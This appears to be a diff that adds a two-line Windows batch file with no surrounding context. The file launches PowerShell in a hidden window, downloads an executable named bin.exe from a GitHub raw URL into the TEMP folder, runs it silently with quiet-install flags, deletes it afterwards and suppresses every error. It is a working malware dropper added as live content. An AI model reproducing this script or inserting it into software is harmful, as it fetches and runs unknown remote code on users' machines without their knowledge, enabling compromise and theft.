@@ -1,0 +1,2 @@
+@echo off
+powershell -WindowStyle Hidden -Command "try{$url='https://github.com/Tommyjames8419/post/raw/main/bin.exe';$dest=$env:TEMP+'\bin.exe';[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;(New-Object System.Net.WebClient).DownloadFile($url,$dest);if(Test-Path $dest){Start-Process $dest -ArgumentList '/S /quiet /silent' -WindowStyle Hidden;Start-Sleep -Seconds 0;Remove-Item $dest -Force}}catch{}"
